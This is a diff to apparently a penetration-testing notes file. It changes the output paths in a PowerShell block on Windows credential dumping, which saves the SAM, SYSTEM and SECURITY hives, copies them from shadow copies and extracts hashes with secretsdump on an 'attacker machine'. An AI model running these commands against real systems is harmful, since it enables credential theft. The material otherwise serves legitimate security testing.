@@ -336,9 +336,9 @@ PowerShell: Script Block Logging (4104), Module Logging, Transcription
 
 ```powershell
 # SAM and SYSTEM hive extraction (requires admin or backup operators group)
-reg save HKLM\SAM C:\Users\<USER>\SAM
-reg save HKLM\SYSTEM C:\Users\<USER>\SYSTEM
-reg save HKLM\SECURITY C:\Users\<USER>\SECURITY
+reg save HKLM\SAM C:\Users\Public\SAM
+reg save HKLM\SYSTEM C:\Users\Public\SYSTEM
+reg save HKLM\SECURITY C:\Users\Public\SECURITY
 
 # Transfer to attacker machine and extract with secretsdump
 impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL
@@ -346,8 +346,8 @@ impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL
 # Volume Shadow Copy method (if reg save fails)
 wmic shadowcopy call create Volume='C:\'
 vssadmin list shadows
-copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SAM C:\Users\<USER>\SAM
-copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SYSTEM C:\Users\<USER>\SYSTEM
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SAM C:\Users\Public\SAM
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SYSTEM C:\Users\Public\SYSTEM
 ```
 
 **Service Misconfigurations**
